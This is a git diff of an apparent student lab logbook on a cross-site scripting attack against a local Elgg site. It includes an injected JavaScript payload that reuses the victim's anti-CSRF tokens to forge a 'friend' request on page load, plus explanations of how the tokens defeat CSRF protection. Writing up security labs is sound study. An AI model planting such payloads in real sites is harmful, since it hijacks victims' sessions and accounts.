@@ -4,9 +4,9 @@
 
 - As the websites for this lab are hosted by the container 10.9.0.5, we mapped them to this IP address by adding the entries to /etc/hosts.
 
-![Image 2](/assets/LOGBOOK7/7_after_setup.png)
+![Image 2](/assets/LOGBOOK7/7_setup.png)
 
-- We started docker containers using `docker-compose up -d`.
+- Docker containers were started using `docker-compose up -d`. We used `docker ps` to find out the container's id and `docker exec -it <id> /bin/bash` to start a shell on that container.
 
 ![Image 3](/assets/LOGBOOK7/7_docker.png)
 
@@ -65,18 +65,17 @@ Listening on 0.0.0.0 5555
 
 ![Image 11](/assets/LOGBOOK7/7_task4_url.png)
 
-- From the code provided to us in the lab guide, we modified the `var sendurl` with our target URL and added `Ajax.withCredentials=false;` to bypass the browser's strict Same-Origin Policy (SOP) enforcement.
+- From the code provided to us in the lab guide, we modified the `var sendurl` with our target URL.
 
 ```bash
 <script type="text/javascript">
 window.onload = function () {
     var Ajax=null;
-    var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;
-    var token="&__elgg_token="+elgg.security.token.__elgg_token;
+    var ts="&__elgg_ts="+elgg.security.token.__elgg_ts; // 1
+    var token="&__elgg_token="+elgg.security.token.__elgg_token; // 2
     var sendurl="/action/friends/add?friend=59" + ts + token; 
     Ajax=new XMLHttpRequest();
     Ajax.open("GET", sendurl, true);
-    Ajax.withCredentials=false;
     Ajax.send();
 }
 </script>
@@ -96,8 +95,21 @@ window.onload = function () {
 
 ### Question 1 -  Explain the purpose of Lines 1 and 2, why are they are needed?
 
+- Line 1 gets the current timestamp value (__elgg_ts) from the victim's session data stored in the browser's memory (elgg.security.token).
+
+- Line 2 retrieves the security token value (__elgg_token) associated with the victim's session.
+
+- These values together serve as an Anti-CSRF (Cross-Site Request Forgery) defense mechanism implemented by Elgg.
+
+- The Elgg server expects all action requests to include the correct, valid timestamp and token belonging to the user's session. Without them, the server rejects the request.
+
+- By including `elgg.security.token.__elgg_ts` and `elgg.security.token.__elgg_token` in the request it appears to be legitimate to the server, bypassing the CSRF protection.
+
 ### Question 2 - If the Elgg application only provide the Editor mode for the "About you" field, can you still launch a successful attack?
 
+- No, if only Editor mode was provided we would not be able to launch attack because of input sanitization.
+
+- We observed that by writing `<script>alert('XSS');</script>` in text mode and when inspecting the HTML we viewed that it turns into `<p>&lt;script&gt;alert('XSS');&lt;/script&gt;</p>`.
 
 # Question 2
 
